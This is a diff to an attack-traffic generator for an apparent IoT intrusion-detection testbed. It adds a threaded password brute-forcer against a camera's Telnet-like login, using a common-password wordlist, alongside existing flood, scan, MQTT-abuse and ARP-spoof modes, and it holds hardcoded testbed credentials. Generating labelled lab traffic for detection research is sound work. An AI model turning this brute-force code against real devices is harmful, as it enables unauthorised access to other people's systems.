@@ -13,6 +13,8 @@ benign device's container for the attacker-identity control, ADR-009):
   mqtt_topic_abuse : MQTT subscribe/publish to topics the client id is not allowed to use (broker ACL).
   arp_spoof  : ARP replies that claim ARP_CLAIM_IP (the gateway) for this container's own MAC, to everyone or only to
                ARP_VICTIM_IP. The right address is sent afterwards; if it cannot be learned first, nothing is sent.
+  login_bruteforce : password guesses against a camera's Telnet-like login (devices/login_service.py), RATE_PPS connections per
+               second in parallel, LOGIN_TRIES guesses on each. Made-up words only; the right password is not among them.
   none       : no attack at all (benign-only control); with ATTACK_BENIGN_PHASE=1 the container
                only runs its benign phases and logs no *_begin/*_end event.
 
@@ -75,6 +77,8 @@ MODBUS_PEER = os.environ.get("MODBUS_PEER") or BROKER_HOST.rsplit(".", 1)[0] + "
 SPORTS = tuple(int(p) for p in (os.environ.get("ATTACK_SPORTS") or "1024-65535").split("-"))
 SCAN_BIND = bool(os.environ.get("ATTACK_SPORTS"))           # connect() scans pick a kernel port unless a range is set
 ICMP_RANDOM_ID = os.environ.get("ICMP_RANDOM_ID", "0") == "1"  # pre-phase-3 behaviour: a new echo id per packet
+LOGIN_TRIES = int(os.environ.get("LOGIN_TRIES", "1"))        # guesses per connection; the service hangs up after 3
+LOGIN_WORDS = ("admin", "password", "123456", "root", "letmein", "camera", "default", "secret")
 CLIENT_ID = os.environ.get("ATTACK_CLIENT_ID") or DEVICE_ID  # topic abuse from a device that keeps its own session
 # Testbed-only credentials (broker password file is built from the first pair in brokers/Dockerfile).
 GOOD_USER, GOOD_PASS = "operator", "iot-demo-pass"
@@ -411,6 +415,60 @@ def arp_spoof():
         log("arp_repair_sent", claimed_ip=ARP_CLAIM_IP, mac=true)
 
 
+def login_bruteforce():
+    """Every connection has its own thread: the service answers a wrong password only after a pause, so guessing one after
+    the other would set the pace. Credentials and source ports are drawn here, so SEED fixes them."""
+    import threading
+
+    users = ("admin", "root", "user", GOOD_USER)           # a real username with wrong passwords too
+    done, errors, threads, used = [], [], [], [0]
+
+    def until(s, *ends):
+        got = b""
+        while not got.endswith(ends) and (part := s.recv(256)):
+            got += part
+        return got
+
+    def guess(s, pairs):
+        try:
+            with s:
+                s.connect((TARGET_IP, TARGET_PORT))
+                until(s, b"login: ")
+                for user, word in pairs:
+                    s.sendall(user.encode() + b"\r\n")
+                    until(s, b"Password: ")
+                    s.sendall(word.encode() + b"\r\n")
+                    done.append(b"incorrect" in until(s, b"login: ", b"$ "))
+        except OSError as e:
+            errors.append(str(e))
+
+    def one(_):
+        while True:
+            s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+            s.settimeout(10)
+            if not SCAN_BIND:
+                break
+            used[0] += 1
+            try:
+                s.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+                s.bind(("", next_port(used[0] - 1)))
+                break
+            except OSError as e:
+                s.close()
+                if e.errno != errno.EADDRINUSE:
+                    raise
+        threads.append(threading.Thread(target=guess, args=(s, [(rng.choice(users), rng.choice(LOGIN_WORDS)) for _ in range(LOGIN_TRIES)])))
+        threads[-1].start()
+
+    log("bruteforce_begin", target=TARGET_IP, port=TARGET_PORT, connections_per_s=min(RATE_PPS, MAX_PPS), tries=LOGIN_TRIES)
+    try:
+        paced_loop(paced(RATE_PPS), DURATION_S, one)
+    finally:
+        for t in threads:
+            t.join()
+        log("bruteforce_end", connections=len(threads), guesses=len(done), refused=sum(done), errors=errors[:5], failed=len(errors))
+
+
 # The subnets the compose files create (default, condition C). New lab networks are added here, not by environment.
 LAB_NETS = tuple(map(ip_network, ("10.10.1.0/24", "10.10.2.0/24", "10.20.31.0/24", "10.20.47.0/24")))
 
@@ -435,7 +493,7 @@ def main():
         time.sleep(START_OFFSET_S)  # the scenario's label_window start_offset_s matches this
     fn = {"flood_tcp": syn_flood, "scan_port": port_scan, "flood_udp": lambda: flood("udp"),
           "flood_icmp": lambda: flood("icmp"), "scan_host": host_sweep, "mqtt_auth_abuse": mqtt_auth_abuse,
-          "mqtt_topic_abuse": mqtt_topic_abuse, "arp_spoof": arp_spoof, "none": lambda: log("no_attack")}.get(ATTACK_FAMILY)
+          "mqtt_topic_abuse": mqtt_topic_abuse, "arp_spoof": arp_spoof, "login_bruteforce": login_bruteforce, "none": lambda: log("no_attack")}.get(ATTACK_FAMILY)
     if fn is None:
         log("error", reason="unknown ATTACK_FAMILY", family=ATTACK_FAMILY)
     else:
